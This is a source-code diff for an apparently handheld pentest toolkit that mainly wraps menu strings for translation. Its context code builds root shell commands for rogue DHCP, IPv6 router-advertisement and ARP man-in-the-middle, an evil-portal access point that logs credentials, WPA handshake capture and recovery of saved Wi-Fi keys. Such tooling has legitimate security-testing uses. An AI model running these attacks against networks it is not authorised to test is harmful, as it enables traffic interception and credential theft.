         if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
         const std::string cmd =
             "printf 'nameserver %s\\n' " + dns + " > /etc/resolv.conf && echo 'set resolv.conf:' && cat /etc/resolv.conf";
-        return make_run(vm, assets, "Switch DNS", root_stream_worker("setting DNS " + dns, {"/bin/sh", "-c", cmd}), tool_help(id));
+        return make_run(vm, assets, tr("Switch DNS"), root_stream_worker("setting DNS " + dns, {"/bin/sh", "-c", cmd}), tool_help(id));
     }
-    return ask_then(vm, assets, id, "Switch DNS", "DNS server IP", "", "run");
+    return ask_then(vm, assets, id, tr("Switch DNS"), tr("DNS server IP"), "", "run");
 }
 
 // Rogue DHCP: become a DHCP server on the active interface, handing clients a chosen
 // gateway/DNS (redirect/MITM). Lease range derived from the interface's /24. Wraps dnsmasq.
 Screen make_rogue_dhcp(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::NetRogueDhcp;
-    if (Screen miss = offer_if_missing(vm, assets, "Rogue DHCP", {"dnsmasq"})) return miss;
+    if (Screen miss = offer_if_missing(vm, assets, tr("Rogue DHCP"), {"dnsmasq"})) return miss;
     if (st.name == "run") {
         const std::string gw = trim(st.arg);
         if (gw.empty() || !valid_host(gw))
-            return make_info(vm, assets, "Rogue DHCP",
+            return make_info(vm, assets, tr("Rogue DHCP"),
                              "Enter the gateway/DNS IP to hand out (usually your own IP, e.g. 192.168.1.5).");
         if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
         std::string err;
         const auto route = platform::default_route_iface(err);
         if (route.name.empty())
-            return make_info(vm, assets, "Rogue DHCP",
+            return make_info(vm, assets, tr("Rogue DHCP"),
                              "No active interface" + (err.empty() ? std::string() : ": " + err));
         const std::string cmd =
             "base=$(ip -o -4 addr show " + route.name +
@@ -6919,19 +6928,19 @@ Screen make_rogue_dhcp(VM& vm, AssetManager& assets, const Stage& st) {
             "exec dnsmasq -d --bind-interfaces -i " + route.name + " -p 0 --dhcp-authoritative "
             "--log-dhcp --dhcp-range=${base}.100,${base}.200,1h --dhcp-option=3," + gw +
             " --dhcp-option=6," + gw;
-        return make_run(vm, assets, "Rogue DHCP",
+        return make_run(vm, assets, tr("Rogue DHCP"),
                         root_stream_worker("rogue DHCP on " + route.name + " -> gw " + gw,
                                            {"/bin/bash", "-c", cmd}),
                         tool_help(id));
     }
-    return ask_then(vm, assets, id, "Rogue DHCP", "gateway/DNS IP to hand out", "", "run");
+    return ask_then(vm, assets, id, tr("Rogue DHCP"), tr("gateway/DNS IP to hand out"), "", "run");
 }
 
 // IPv6-RA MITM: advertise this host as the default IPv6 router (SLAAC) so IPv6 traffic
 // routes through us. The "become the router" variant (fake_router6), not a flood.
 Screen make_ipv6_ra_mitm(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::NetIpv6RaMitm;
-    if (Screen miss = offer_if_missing(vm, assets, "IPv6-RA MITM", {"fake_router6"})) return miss;
+    if (Screen miss = offer_if_missing(vm, assets, tr("IPv6-RA MITM"), {"fake_router6"})) return miss;
     auto is_prefix_ch = [](char c) {
         return (c >= '0' && c <= '9') || (c >= 'a' && c <= 'f') || (c >= 'A' && c <= 'F') || c == ':' ||
                c == '/';
@@ -6942,49 +6951,49 @@ Screen make_ipv6_ra_mitm(VM& vm, AssetManager& assets, const Stage& st) {
         for (char c : prefix)
             if (!is_prefix_ch(c)) ok = false;
         if (!ok)
-            return make_info(vm, assets, "IPv6-RA MITM",
+            return make_info(vm, assets, tr("IPv6-RA MITM"),
                              "Enter an IPv6 prefix to advertise, e.g. 2001:db8:1::/64.");
         if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
         const std::string bin = which_bin("fake_router6");
         std::string err;
         const auto route = platform::default_route_iface(err);
         if (route.name.empty())
-            return make_info(vm, assets, "IPv6-RA MITM",
+            return make_info(vm, assets, tr("IPv6-RA MITM"),
                              "No active interface" + (err.empty() ? std::string() : ": " + err));
-        return make_run(vm, assets, "IPv6-RA MITM",
+        return make_run(vm, assets, tr("IPv6-RA MITM"),
                         root_stream_worker("fake_router6 on " + route.name, {bin, route.name, prefix}),
                         tool_help(id));
     }
-    return ask_then(vm, assets, id, "IPv6-RA MITM", "IPv6 prefix e.g. 2001:db8:1::/64", "", "run");
+    return ask_then(vm, assets, id, tr("IPv6-RA MITM"), "IPv6 prefix e.g. 2001:db8:1::/64", "", "run");
 }
 
 // Network Hijacking: ARP MITM a victim <-> gateway with IP forwarding on (intercept,
 // not cut). Wraps arpspoof (dsniff).
 Screen make_arp_mitm(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::NetArpMitm;
-    if (Screen miss = offer_if_missing(vm, assets, "Network Hijack", {"arpspoof"})) return miss;
+    if (Screen miss = offer_if_missing(vm, assets, tr("Network Hijack"), {"arpspoof"})) return miss;
     if (st.name == "run") {
         const std::string target = trim(st.arg);
-        if (target.empty() || !valid_host(target)) return make_info(vm, assets, "Network Hijack", "Enter the victim IP.");
+        if (target.empty() || !valid_host(target)) return make_info(vm, assets, tr("Network Hijack"), "Enter the victim IP.");
         if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
         std::string err;
         const auto route = platform::default_route_iface(err);
         if (route.name.empty() || route.gateway.empty())
-            return make_info(vm, assets, "Network Hijack",
+            return make_info(vm, assets, tr("Network Hijack"),
                              "No default gateway" + (err.empty() ? std::string() : ": " + err));
         const std::string cmd = "sysctl -w net.ipv4.ip_forward=1 >/dev/null; exec arpspoof -i " +
                                 route.name + " -t " + target + " -r " + route.gateway;
-        return make_run(vm, assets, "Network Hijack",
+        return make_run(vm, assets, tr("Network Hijack"),
                         root_stream_worker("MITM " + target + " <-> " + route.gateway, {"/bin/sh", "-c", cmd}), tool_help(id));
     }
-    return ask_then(vm, assets, id, "Network Hijack", "victim IP", "", "run");
+    return ask_then(vm, assets, id, tr("Network Hijack"), tr("victim IP"), "", "run");
 }
 
 // Reverse TCP Tunnel: expose a device-local port on a remote host via ssh -R.
 // Key-based auth only (BatchMode); runs under the elevated session's ssh config.
 Screen make_reverse_tunnel(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::NetReverseTunnel;
-    if (Screen miss = offer_if_missing(vm, assets, "Reverse Tunnel", {"ssh"})) return miss;
+    if (Screen miss = offer_if_missing(vm, assets, tr("Reverse Tunnel"), {"ssh"})) return miss;
     if (st.name == "run") {
         std::vector<std::string> tok;
         {
@@ -6997,24 +7006,24 @@ Screen make_reverse_tunnel(VM& vm, AssetManager& assets, const Stage& st) {
             if (!cur.empty()) tok.push_back(cur);
         }
         if (tok.size() != 3)
-            return make_info(vm, assets, "Reverse Tunnel",
+            return make_info(vm, assets, tr("Reverse Tunnel"),
                              "Enter: user@host remote_port local_port  (e.g. me@1.2.3.4 8022 22).");
         const std::string dest = tok[0];
         const std::string rport = tok[1], lport = tok[2];
         if (dest.find('@') == std::string::npos)
-            return make_info(vm, assets, "Reverse Tunnel", "Destination must be user@host.");
+            return make_info(vm, assets, tr("Reverse Tunnel"), "Destination must be user@host.");
         for (const auto& p : {rport, lport})
             for (char c : p)
-                if (c < '0' || c > '9') return make_info(vm, assets, "Reverse Tunnel", "Ports must be numeric.");
+                if (c < '0' || c > '9') return make_info(vm, assets, tr("Reverse Tunnel"), "Ports must be numeric.");
         if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
         const std::string fwd = rport + ":localhost:" + lport;
-        return make_run(vm, assets, "Reverse Tunnel",
+        return make_run(vm, assets, tr("Reverse Tunnel"),
                         root_stream_worker("ssh -R " + fwd + " -> " + dest,
                                            {"ssh", "-N", "-o", "BatchMode=yes", "-o",
                                             "StrictHostKeyChecking=accept-new", "-o",
                                             "ExitOnForwardFailure=yes", "-R", fwd, dest}), tool_help(id));
     }
-    return ask_then(vm, assets, id, "Reverse Tunnel", "user@host rport lport (e.g. me@1.2.3.4 8022 22)", "", "run");
+    return ask_then(vm, assets, id, tr("Reverse Tunnel"), "user@host rport lport (e.g. me@1.2.3.4 8022 22)", "", "run");
 }
 
 // Change MAC: set the active interface's MAC (random locally-administered, or a given
@@ -7030,7 +7039,7 @@ Screen make_change_mac(VM& vm, AssetManager& assets, const Stage& st) {
         std::string err;
         const auto r = platform::default_route_iface(err);
         if (r.name.empty())
-            return make_info(vm, assets, "Change MAC",
+            return make_info(vm, assets, tr("Change MAC"),
                              "No active interface" + (err.empty() ? std::string() : ": " + err));
         const bool random = (a.empty() || a == "r" || a == "random");
         std::string macexpr;
@@ -7040,16 +7049,16 @@ Screen make_change_mac(VM& vm, AssetManager& assets, const Stage& st) {
         } else {
             bool ok = (a.size() == 17);
             for (size_t i = 0; ok && i < a.size(); ++i) ok = (i % 3 == 2) ? (a[i] == ':') : is_hex(a[i]);
-            if (!ok) return make_info(vm, assets, "Change MAC", "Enter 'random' or a MAC like 02:11:22:33:44:55.");
+            if (!ok) return make_info(vm, assets, tr("Change MAC"), "Enter 'random' or a MAC like 02:11:22:33:44:55.");
             macexpr = a;
         }
         const std::string cmd = "M=\"" + macexpr + "\"; ip link set dev " + r.name + " down && ip link set dev " +
                                 r.name + " address \"$M\" && ip link set dev " + r.name +
                                 " up && ip -o link show " + r.name + " | grep -o 'link/ether [0-9a-f:]*'";
-        return make_run(vm, assets, "Change MAC",
+        return make_run(vm, assets, tr("Change MAC"),
                         root_stream_worker("setting MAC on " + r.name, {"/bin/bash", "-c", cmd}), tool_help(id));
     }
-    return ask_then(vm, assets, id, "Change MAC", "'random' or a MAC", "random", "run");
+    return ask_then(vm, assets, id, tr("Change MAC"), tr("'random' or a MAC"), "random", "run");
 }
 
 // Live sniffer that tees tcpdump lines to log_path (for on-device View later).
@@ -7146,12 +7155,12 @@ Screen make_wifi_sniffer(VM& vm, AssetManager& assets, const Stage& st) {
         std::vector<MenuEntry> e;
         for (const auto& n : names) e.push_back(stage_entry(vm, id, n, "open", n));
         if (e.empty()) e.push_back({"No saved captures yet", [&vm]() { vm.go_back(); }});
-        return make_options(vm, assets, "Sniffer captures", std::move(e));
+        return make_options(vm, assets, tr("Sniffer captures"), std::move(e));
     }
 
     if (st.name == "open") {
         if (!safe_file_name(st.arg) || st.arg.rfind("sniff-", 0) != 0)
-            return make_info(vm, assets, "Sniffer", "Bad capture name");
+            return make_info(vm, assets, tr("Sniffer"), "Bad capture name");
         const std::string path = (fs::path(dir) / st.arg).string();
         const std::string text = read_text_file(path);
         if (text.empty()) return make_info(vm, assets, st.arg, "(empty file)");
@@ -7162,9 +7171,9 @@ Screen make_wifi_sniffer(VM& vm, AssetManager& assets, const Stage& st) {
 
     if (st.name == "saveask") {
         const std::string tmp = st.arg;
-        return make_options(vm, assets, "Save capture?",
-                            {{"Save...", [&vm, id, tmp]() { nav(vm, id, "savename", tmp); }},
-                             {"Discard", [&vm, id, tmp]() {
+        return make_options(vm, assets, tr("Save capture?"),
+                            {{tr("Save..."), [&vm, id, tmp]() { nav(vm, id, "savename", tmp); }},
+                             {tr("Discard"), [&vm, id, tmp]() {
                                   std::error_code ec;
                                   fs::remove(tmp, ec);
                                   nav(vm, id, "");
@@ -7201,7 +7210,7 @@ Screen make_wifi_sniffer(VM& vm, AssetManager& assets, const Stage& st) {
     }
 
     if (st.name == "capture") {
-        if (Screen miss = offer_if_missing(vm, assets, "Sniffer", {"tcpdump"})) return miss;
+        if (Screen miss = offer_if_missing(vm, assets, tr("Sniffer"), {"tcpdump"})) return miss;
         if (Screen need = require_root_session(vm, assets, id, "capture"); need) return need;
         const std::string bin = which_bin("tcpdump");
         const std::string tmp = "/tmp/kvxputerzero-sniff-" + timestamp_name() + ".txt";
@@ -7217,24 +7226,24 @@ Screen make_wifi_sniffer(VM& vm, AssetManager& assets, const Stage& st) {
         if (monitor_adapter_selected()) {
             if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, "capture");
             const std::string mon = platform::load_monitor_iface();
-            return make_run(vm, assets, "Sniffer",
+            return make_run(vm, assets, tr("Sniffer"),
                             sniffer_capture_worker("802.11 sniffer", tmp, mon,
                                                    {bin, "-l", "-e", "-n", "-i", mon}),
                             after);
         }
         std::string err;
         const auto r = platform::default_route_iface(err);
-        if (r.name.empty()) return make_info(vm, assets, "Sniffer", "No interface available.");
-        return make_run(vm, assets, "Sniffer",
+        if (r.name.empty()) return make_info(vm, assets, tr("Sniffer"), "No interface available.");
+        return make_run(vm, assets, tr("Sniffer"),
                         sniffer_capture_worker("traffic on " + r.name + " (no monitor adapter)", tmp, "",
                                                {bin, "-l", "-n", "-i", r.name}),
                         after);
     }
 
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Capture", "capture"));
-    e.push_back(stage_entry(vm, id, "View", "view"));
-    return make_options(vm, assets, "Sniffer", std::move(e));
+    e.push_back(stage_entry(vm, id, tr("Capture"), "capture"));
+    e.push_back(stage_entry(vm, id, tr("View"), "view"));
+    return make_options(vm, assets, tr("Sniffer"), std::move(e));
 }
 
 // Handshake / PMKID capture: hcxdumptool on the monitor adapter -> hashcat 22000.
@@ -7242,10 +7251,10 @@ Screen make_wifi_sniffer(VM& vm, AssetManager& assets, const Stage& st) {
 Screen make_wifi_handshake(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::WifiHandshake;
     if (!monitor_adapter_selected())
-        return make_info(vm, assets, "Handshake / PMKID",
+        return make_info(vm, assets, tr("Handshake / PMKID"),
                          "Select a USB monitor adapter first (WiFi -> Monitor adapter). 802.11 "
                          "capture needs monitor mode.");
-    if (Screen miss = offer_if_missing(vm, assets, "Handshake / PMKID", {"hcxdumptool"})) return miss;
+    if (Screen miss = offer_if_missing(vm, assets, tr("Handshake / PMKID"), {"hcxdumptool"})) return miss;
     if (Screen need = require_root_session(vm, assets, id, st.name); need) return need;
     if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, st.name);
     const std::string mon = platform::load_monitor_iface();
@@ -7254,7 +7263,7 @@ Screen make_wifi_handshake(VM& vm, AssetManager& assets, const Stage& st) {
     const std::string file = "/tmp/kvxputerzero-captures/wpa-" + timestamp_name() + ".pcapng";
     // monitor_tcpdump_worker holds the adapter in monitor mode (modern hcxdumptool no
     // longer sets it itself) and runs the given command on the held capture iface.
-    return make_run(vm, assets, "Handshake / PMKID",
+    return make_run(vm, assets, tr("Handshake / PMKID"),
                     monitor_tcpdump_worker("capture -> " + file, mon,
                                            {which_bin("hcxdumptool"), "-i", mon, "-w", file}),
                     tool_help(id));
@@ -7333,7 +7342,7 @@ tail -n +1 -f "$DIR/creds.log"
 // Needs root, hostapd/dnsmasq/python3, and an AP-capable Wi-Fi adapter.
 Screen make_evil_portal(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::WifiEvilPortal;
-    if (Screen miss = offer_if_missing(vm, assets, "Evil Portal", {"hostapd", "dnsmasq", "python3"}))
+    if (Screen miss = offer_if_missing(vm, assets, tr("Evil Portal"), {"hostapd", "dnsmasq", "python3"}))
         return miss;
     const std::string portals_dir = ensure_subdir("portals");
     // Shell-safe filename: safe_file_name + a strict charset (the name is embedded in the
@@ -7351,15 +7360,15 @@ Screen make_evil_portal(VM& vm, AssetManager& assets, const Stage& st) {
         const auto nl = a.find('\n');
         const std::string frontend = (nl == std::string::npos) ? std::string() : a.substr(0, nl);
         const std::string ssid = trim((nl == std::string::npos) ? a : a.substr(nl + 1));
-        if (ssid.empty()) return make_info(vm, assets, "Evil Portal", "Enter an SSID for the rogue AP.");
-        if (ssid.size() > 32) return make_info(vm, assets, "Evil Portal", "SSID must be 32 characters or fewer.");
+        if (ssid.empty()) return make_info(vm, assets, tr("Evil Portal"), "Enter an SSID for the rogue AP.");
+        if (ssid.size() > 32) return make_info(vm, assets, tr("Evil Portal"), "SSID must be 32 characters or fewer.");
         for (char c : ssid) {
             const bool ok = (c >= 'a' && c <= 'z') || (c >= 'A' && c <= 'Z') || (c >= '0' && c <= '9') ||
                             c == ' ' || c == '-' || c == '_' || c == '.';
-            if (!ok) return make_info(vm, assets, "Evil Portal", "SSID: letters, digits, space, - _ . only.");
+            if (!ok) return make_info(vm, assets, tr("Evil Portal"), "SSID: letters, digits, space, - _ . only.");
         }
         if (!frontend.empty() && !name_safe(frontend))
-            return make_info(vm, assets, "Evil Portal", "Frontend file name has unsupported characters.");
+            return make_info(vm, assets, tr("Evil Portal"), "Frontend file name has unsupported characters.");
         if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
         std::string iface;
         if (monitor_adapter_selected()) {
@@ -7369,11 +7378,11 @@ Screen make_evil_portal(VM& vm, AssetManager& assets, const Stage& st) {
             iface = platform::default_route_iface(err).name;
         }
         if (iface.empty())
-            return make_info(vm, assets, "Evil Portal",
+            return make_info(vm, assets, tr("Evil Portal"),
                              "No Wi-Fi interface available. Select an AP-capable adapter in "
                              "WiFi -> Monitor adapter.");
         const std::string frontend_path = frontend.empty() ? std::string() : (portals_dir + "/" + frontend);
-        return make_run(vm, assets, "Evil Portal",
+        return make_run(vm, assets, tr("Evil Portal"),
                         root_stream_worker("AP '" + ssid + "' on " + iface,
                                            {"/bin/bash", "-c",
                                             build_evil_portal_script(iface, ssid, frontend_path)}),
@@ -7382,7 +7391,7 @@ Screen make_evil_portal(VM& vm, AssetManager& assets, const Stage& st) {
 
     if (st.name == "ssid") {
         const std::string frontend = st.arg;  // carried frontend file ("" = built-in)
-        return make_prompt(vm, assets, "Evil Portal", "rogue AP SSID", "",
+        return make_prompt(vm, assets, tr("Evil Portal"), tr("rogue AP SSID"), "",
                            [&vm, id, frontend](const std::string& ssid) {
                                nav(vm, id, "run", frontend + "\n" + trim(ssid));
                            });
@@ -7391,7 +7400,7 @@ Screen make_evil_portal(VM& vm, AssetManager& assets, const Stage& st) {
     // Initial: pick the portal frontend from the portals/ folder (drop .html files there),
     // or use the built-in login page.
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Built-in login page", "ssid", ""));
+    e.push_back(stage_entry(vm, id, tr("Built-in login page"), "ssid", ""));
     std::error_code ec;
     for (const auto& de : fs::directory_iterator(portals_dir, ec)) {
         std::error_code ec2;
@@ -7399,8 +7408,8 @@ Screen make_evil_portal(VM& vm, AssetManager& assets, const Stage& st) {
         const std::string n = de.path().filename().string();
         if (name_safe(n)) e.push_back(stage_entry(vm, id, n, "ssid", n));
     }
-    e.push_back({"(drop .html in " + portals_dir + ")", [&vm]() { vm.go_back(); }});
-    return make_options(vm, assets, "Portal frontend", std::move(e));
+    e.push_back({sfmt(tr("(drop .html in %s)"), portals_dir.c_str()), [&vm]() { vm.go_back(); }});
+    return make_options(vm, assets, tr("Portal frontend"), std::move(e));
 }
 
 // WiFi Pass Recovery: list this device's saved Wi-Fi networks and their PSKs
@@ -7420,7 +7429,7 @@ Screen make_pass_recovery(VM& vm, AssetManager& assets, const Stage& st) {
               "p=$(grep -a '^psk=' \"$f\" | head -1 | cut -d= -f2); "
               "printf '%s : %s\\n' \"${s:-$f}\" \"${p:-(open/none)}\"; done; echo '(done)'";
     }
-    return make_run(vm, assets, "WiFi Pass Recovery",
+    return make_run(vm, assets, tr("WiFi Pass Recovery"),
                     root_stream_worker("reading saved networks", {"/bin/bash", "-c", cmd}), tool_help(id));
 }
 
@@ -7428,15 +7437,15 @@ Screen make_pass_recovery(VM& vm, AssetManager& assets, const Stage& st) {
 Screen make_wifi_probes(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::WifiProbes;
     if (!monitor_adapter_selected())
-        return make_info(vm, assets, "Probes",
+        return make_info(vm, assets, tr("Probes"),
                          "Select a USB monitor adapter first (WiFi -> Monitor adapter). Probe-request "
                          "capture needs monitor mode.");
-    if (Screen miss = offer_if_missing(vm, assets, "Probes", {"tcpdump"})) return miss;
+    if (Screen miss = offer_if_missing(vm, assets, tr("Probes"), {"tcpdump"})) return miss;
     if (Screen need = require_root_session(vm, assets, id, st.name); need) return need;
     if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, st.name);
     const std::string bin = which_bin("tcpdump");
     const std::string mon = platform::load_monitor_iface();
-    return make_run(vm, assets, "Probes",
+    return make_run(vm, assets, tr("Probes"),
                     monitor_tcpdump_worker("probe requests", mon,
                                            {bin, "-l", "-e", "-n", "-i", mon, "type", "mgt", "subtype",
                                             "probe-req"}),
@@ -7447,8 +7456,8 @@ Screen make_kvxgotchi(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::WifiKvxgotchi;
     if (!monitor_adapter_selected())
         return make_info(vm, assets, "Kvxgotchi",
-                         "Select a USB monitor adapter first (WiFi -> Monitor adapter). Passive WPA "
-                         "harvesting needs monitor mode.");
+                         tr("Select a USB monitor adapter first (WiFi > Monitor adapter). Passive WPA "
+                            "harvesting needs monitor mode."));
     if (Screen miss = offer_if_missing(vm, assets, "Kvxgotchi", {"hcxdumptool"})) return miss;
     if (Screen need = require_root_session(vm, assets, id, st.name); need) return need;
     if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, st.name);
@@ -7549,7 +7558,7 @@ Screen make_sip_options(VM& vm, AssetManager& assets, const Stage& st) {
             else log(r.status_line.empty() ? "no reply" : r.status_line);
         });
     }
-    return ask_then(vm, assets, id, "SIP OPTIONS", "host IP", default_gateway_hint(), "run");
+    return ask_then(vm, assets, id, "SIP OPTIONS", tr("host IP"), default_gateway_hint(), "run");
 }
 
 Screen make_ldap_read(VM& vm, AssetManager& assets, const Stage& st) {
@@ -7607,7 +7616,7 @@ Screen make_ldap_read(VM& vm, AssetManager& assets, const Stage& st) {
             for (const auto& line : r.lines) log(line);
         });
     }
-    return ask_then(vm, assets, id, "LDAP host", "host IP", default_gateway_hint(), "ask_base");
+    return ask_then(vm, assets, id, "LDAP host", tr("host IP"), default_gateway_hint(), "ask_base");
 }
 
 screen::InfoScreen::WorkerFn ble_status_info_worker(const char* name_sub, const char* svc_sub) {
@@ -7669,7 +7678,7 @@ Screen make_none(VM& vm, AssetManager& assets, const Stage& st) {
                               ok ? view::StatusPillKind::Ok : view::StatusPillKind::Missing);
     }
     if (st.name == "gpsfolder") {
-        return make_prompt(vm, assets, "Captures folder", "directory containing .csv captures", captures_dir(),
+        return make_prompt(vm, assets, tr("Captures folder"), tr("directory containing .csv captures"), captures_dir(),
                            [&vm](const std::string& v) {
                                const std::string p = trim(v);
                                if (!p.empty()) write_text_file(tools::config_file("captures_path.txt"), p + "\n");
@@ -7679,13 +7688,13 @@ Screen make_none(VM& vm, AssetManager& assets, const Stage& st) {
     if (st.name == "joystatus") return make_modules_accessory_status(vm, assets, "Unit Joystick", 0x63);
     if (st.name == "pahubstatus") return make_modules_accessory_status(vm, assets, "PaHub", 0x70);
     if (st.name == "filter") {
-        return make_prompt(vm, assets, "Filter tools", "substring (empty = all)", vm.discovery_filter(),
+        return make_prompt(vm, assets, tr("Filter tools"), tr("substring (empty = all)"), vm.discovery_filter(),
                            [&vm](const std::string& v) {
                                vm.set_discovery_filter(trim(v));
                                vm.open_discovery();
                            });
     }
-    if (st.name == "info") return make_info(vm, assets, "Info", st.arg.empty() ? "(nothing)" : st.arg);
+    if (st.name == "info") return make_info(vm, assets, tr("Info"), st.arg.empty() ? tr("(nothing)") : st.arg);
     return make_info(vm, assets, "Tool", "No tool selected");
 }
 
@@ -7705,7 +7714,7 @@ std::unique_ptr<screen::KvxScreen> make_channel_tool_menu(viewmodel::BaseViewMod
 
     auto add_tool = [&](const model::ToolDesc* d) {
         const ToolId tid = d->id;
-        MenuEntry entry{d->label, [&vm, tid]() { vm.open_tool(tid); }, view::tool_icon(tid)};
+        MenuEntry entry{tr(d->label), [&vm, tid]() { vm.open_tool(tid); }, view::tool_icon(tid)};
         if (d->key) entry.launch_id = std::string("tool:") + d->key;
         e.push_back(std::move(entry));
     };
@@ -7719,7 +7728,7 @@ std::unique_ptr<screen::KvxScreen> make_channel_tool_menu(viewmodel::BaseViewMod
     };
 
     if (cid == "ethernet") {
-        e.push_back({"Link status", [&vm]() { nav(vm, ToolId::None, "ethlink"); }});
+        e.push_back({tr("Link status"), [&vm]() { nav(vm, ToolId::None, "ethlink"); }});
         for (const auto* d : tools) add_tool(d);
     } else if (cid == "uhf") {
         add_by_id(ToolId::UhfScan);
@@ -7746,8 +7755,8 @@ std::unique_ptr<screen::KvxScreen> make_channel_tool_menu(viewmodel::BaseViewMod
         add_by_id(ToolId::IButtonRead);
         add_by_id(ToolId::Pn532KillerUart);
         add_by_id(ToolId::UartLlm);
-        e.push_back({"Unit Joystick", [&vm]() { nav(vm, ToolId::None, "joystatus"); }});
-        e.push_back({"PaHub presence", [&vm]() { nav(vm, ToolId::None, "pahubstatus"); }});
+        e.push_back({tr("Unit Joystick"), [&vm]() { nav(vm, ToolId::None, "joystatus"); }});
+        e.push_back({tr("PaHub presence"), [&vm]() { nav(vm, ToolId::None, "pahubstatus"); }});
     } else if (cid == "scripts") {
         add_by_id(ToolId::ScriptsRunner);
         add_by_id(ToolId::PcConnectScripts);
@@ -7776,7 +7785,7 @@ std::unique_ptr<screen::KvxScreen> make_channel_tool_menu(viewmodel::BaseViewMod
     } else if (cid == "wifi" || cid == "ble") {
         // Recon (combined Wi-Fi + BLE + GPS tagged scan) leads both radio menus.
         {
-            MenuEntry entry{"Recon", [&vm]() { vm.open_tool(ToolId::Recon); }, view::tool_icon(ToolId::Recon)};
+            MenuEntry entry{tr("Recon"), [&vm]() { vm.open_tool(ToolId::Recon); }, view::tool_icon(ToolId::Recon)};
             entry.launch_id = "tool:recon";
             e.push_back(std::move(entry));
         }
@@ -7787,7 +7796,7 @@ std::unique_ptr<screen::KvxScreen> make_channel_tool_menu(viewmodel::BaseViewMod
     } else {
         for (const auto* d : tools) add_tool(d);
     }
-    return make_options(vm, assets, ch.label ? ch.label : "Tools", std::move(e));
+    return make_options(vm, assets, tr(ch.label ? ch.label : N_("Tools")), std::move(e));
 }
 
 Screen make_library_detail(VM& vm, AssetManager& assets, const std::string& title,
@@ -7814,17 +7823,17 @@ Screen make_elements(VM& vm, AssetManager& assets, const Stage& st) {
 
     if (st.name == "detail") {
         const tools::Element* e = tools::element_by_z(d, std::atoi(st.arg.c_str()));
-        if (!e) return make_info(vm, assets, "Elements", "Unknown element");
+        if (!e) return make_info(vm, assets, tr("Elements"), "Unknown element"); // i18n-ignore: error
         screen::InfoScreen::Fields info;
         for (auto& kv : tools::element_fields(*e)) info.push_back({std::move(kv.first), std::move(kv.second)});
         return make_info_card(vm, assets, e->symbol + "  " + e->name, std::move(info));
     }
 
-    if (d.items.empty()) return make_info(vm, assets, "Elements", "Element data not found");
+    if (d.items.empty()) return make_info(vm, assets, tr("Elements"), "Element data not found"); // i18n-ignore: error
 
     // "list" = the searchable/sortable sheet; default = the classic periodic grid.
     if (st.name == "list") {
-        auto sheet = std::make_unique<screen::CsvSheetScreen>(vm, assets, "", "Elements",
+        auto sheet = std::make_unique<screen::CsvSheetScreen>(vm, assets, "", tr("Elements"),
                                                               tools::elements_table_csv(d), false, true);
         auto* raw = sheet.get();
         const int z_col = raw->library_col_index("Z");
@@ -7839,7 +7848,7 @@ Screen make_elements(VM& vm, AssetManager& assets, const Stage& st) {
         });
         sheet->set_library_extras([&vm](int) {
             return std::vector<view::widgets::ContextAction>{
-                {"Periodic table", view::ICON_CH_TOOLS, [&vm]() { nav(vm, ToolId::Elements, ""); }},
+                {tr("Periodic table"), view::ICON_CH_TOOLS, [&vm]() { nav(vm, ToolId::Elements, ""); }},
             };
         });
         // 6 open · 7 help (color legend) · 8 periodic table — same jobs as the grid.
@@ -7850,7 +7859,7 @@ Screen make_elements(VM& vm, AssetManager& assets, const Stage& st) {
                 for (const auto& item : tools::category_legend()) {
                     acts.push_back({item.first, view::ICON_INFO, []() {}, false, false});
                 }
-                raw->open_context_menu("Color legend", std::move(acts));
+                raw->open_context_menu(tr("Color legend"), std::move(acts));
             });
         sheet->set_library_nav8(view::ICON_CH_TOOLS, [&vm]() { nav(vm, ToolId::Elements, ""); });
         return sheet;
@@ -7909,7 +7918,7 @@ Screen make_pocket_cvss(VM& vm, AssetManager& assets, const Stage& st) {
             for (auto& kv : tools::cve_fields(*c)) info.push_back({std::move(kv.first), std::move(kv.second)});
             return make_info_card(vm, assets, c->id, std::move(info));
         }
-        if (!tools::cve_is_id(st.arg)) return make_info(vm, assets, "Pocket CVSS", "Unknown CVE");
+        if (!tools::cve_is_id(st.arg)) return make_info(vm, assets, tr("Pocket CVSS"), "Unknown CVE"); // i18n-ignore: error
         // Not in the offline list: look it up live from the cve.org CVE Services API.
         const std::string id = st.arg;
         return make_info_card(
@@ -7919,21 +7928,21 @@ Screen make_pocket_cvss(VM& vm, AssetManager& assets, const Stage& st) {
                 (void)cancel;
                 std::string body, err;
                 if (!platform::curl_fetch("https://cveawg.mitre.org/api/cve/" + id, body, err)) {
-                    out.push_back({"Result", "Not in offline list"});
-                    out.push_back({"Online", "connect to internet to look up (" + err + ")"});
-                    status = "OFFLINE";
+                    out.push_back({N_("Result"), tr("Not in offline list")});
+                    out.push_back({N_("Online"), sfmt(tr("connect to internet to look up (%s)"), err.c_str())});
+                    status = N_("OFFLINE");
                     kind = view::StatusPillKind::Missing;
                     return;
                 }
                 tools::CveEntry e;
                 if (!tools::cve_parse_record(body, e)) {
-                    out.push_back({"Result", "CVE not found on cve.org"});
-                    status = "FAILED";
+                    out.push_back({N_("Result"), "CVE not found on cve.org"}); // i18n-ignore: error
+                    status = "FAILED"; // i18n-ignore: error
                     kind = view::StatusPillKind::Error;
                     return;
                 }
                 for (auto& kv : tools::cve_fields(e)) out.push_back({kv.first, kv.second});
-                out.push_back({"Source", "cve.org (live)"});
